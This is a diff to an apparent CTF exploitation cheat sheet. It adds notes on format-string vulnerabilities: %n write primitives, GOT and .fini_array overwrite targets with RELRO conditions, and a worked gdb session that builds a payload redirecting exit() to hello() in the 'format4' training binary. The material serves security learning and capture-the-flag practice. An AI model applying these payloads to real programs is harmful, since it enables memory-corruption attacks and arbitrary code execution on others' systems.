@@ -1,3 +1,38 @@
 * [ROP + leak](https://github.com/adeptex/CTF/blob/master/time-is.md)
 * [ROP find libc base](https://github.com/Bretley/how2exploit_binary/tree/master/exercise-4)
 * [pwn tips (cn)](http://skysider.com/?p=223)
+
+# Format Strings
+```
+Write UNSIGNED INTEGER VALUE to OFFSET: %VALUEu%OFFSET$n --> %1234u%420$n
+Write NUMBER OF CHARACTERS to OFFSET: %CHARSx%OFFSET$n
+
+Things to look for:
+- Stack based:
+--- Return address
+--- Function pointers
+- Binary based:
+--- GOT 
+----- readelf --relocs fmt.bin
+----- gdb$ p system
+------- write system addr to printf addr for example
+------- RELRO must not be FULL
+--- DTORS
+----- objdump -h -j .fini_array fmt.bin
+------- write to VMA
+------- RELRO must be DISABLED
+
+
+# rewrite exit() call @ 0x08049724 with 0x080484b4 in two short writes
+
+(gdb) shell objdump -t format4 | grep hello
+080484b4 g     F .text	0000001e              hello
+(gdb) shell echo `python -c 'print "\x24\x97\x04\x08" + "\x26\x97\x04\x08"'` > /tmp/a
+(gdb) p 0x0804 - 8
+$2 = 2044
+(gdb) shell echo `python -c 'print "\x24\x97\x04\x08" + "\x26\x97\x04\x08" + "%2044u%5$hn"'` > /tmp/a
+(gdb) p 0x84b4 - 0x0804
+$3 = 31920
+(gdb) shell echo `python -c 'print "\x24\x97\x04\x08" + "\x26\x97\x04\x08" + "%2044u%5$hn" + "%31920u%4$hn"'` > /tmp/a
+(gdb) r < /tmp/a
+```
